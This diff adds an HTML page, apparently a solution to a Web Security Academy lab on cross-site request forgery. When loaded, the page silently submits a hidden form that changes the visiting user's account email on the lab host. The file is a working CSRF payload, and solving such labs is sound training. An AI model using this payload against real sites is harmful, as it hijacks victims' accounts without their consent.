@@ -1,0 +1,14 @@
+<html>
+    <body>
+        <h1>Hello World</h1>
+        <form action="https://0a71001503c9579d80b50d2400b00018.web-security-academy.net/my-account/change-email"
+        method="POST" id="csrf-form"
+        >
+        <input type="hidden" name="email" value="daniyal@outlook.com">
+        </form>
+
+        <script>
+            document.getElementById("csrf-form").submit();
+        </script>
+    </body>
+</html>
